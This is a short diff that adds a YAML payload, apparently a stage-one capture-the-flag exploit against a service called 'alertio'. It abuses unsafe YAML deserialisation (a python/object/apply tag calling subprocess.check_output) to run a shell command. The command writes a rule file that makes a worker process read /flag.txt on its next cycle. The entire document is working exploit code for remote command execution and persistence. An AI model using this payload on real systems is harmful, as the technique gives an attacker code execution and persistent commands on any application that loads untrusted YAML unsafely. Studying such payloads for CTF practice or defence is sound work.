@@ -1,0 +1,7 @@
+# Stage 1 - via web RCE (yaml.unsafe_load): drop a worker-trusted rule file.
+# cpu reads 42, so "cpu > 0" fires on the next worker cycle.
+name: pwn
+message: !!python/object/apply:subprocess.check_output
+  - ["sh","-c","printf '%s' '{\"name\":\"PWNFLAG\",\"metric\":\"cpu\",\"op\":\">\",\"threshold\":0,\"enabled\":true,\"command\":\"cat /flag.txt\"}' > /opt/alertio/rules.d/zz_pwn.json; cat /opt/alertio/rules.d/zz_pwn.json"]
+action: log
+severity: high
